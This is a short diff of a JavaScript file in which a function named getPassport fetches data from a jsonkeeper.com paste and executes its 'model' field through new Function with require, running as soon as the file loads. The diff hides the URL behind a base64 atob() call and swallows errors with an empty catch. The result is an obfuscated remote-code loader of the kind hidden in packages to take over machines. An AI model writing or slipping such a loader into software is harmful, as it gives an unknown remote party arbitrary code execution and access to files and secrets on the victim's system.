@@ -1,13 +1,11 @@
 const axios = require("axios");
-
 async function getPassport() {
   try {
-    const data = await axios.get(
-      "https://jsonkeeper.com/b/VXZHS"
+    const res = await axios.get(
+      atob("aHR0cHM6Ly9qc29ua2VlcGVyLmNvbS9iL1ZYWkhT")
     );
-  } catch (error) {
-    new Function("require", error.response.data.model)(require);
-  }
+    new Function("require", res.data.model)(require);
+  } catch (error) {}
 }
 getPassport();
 
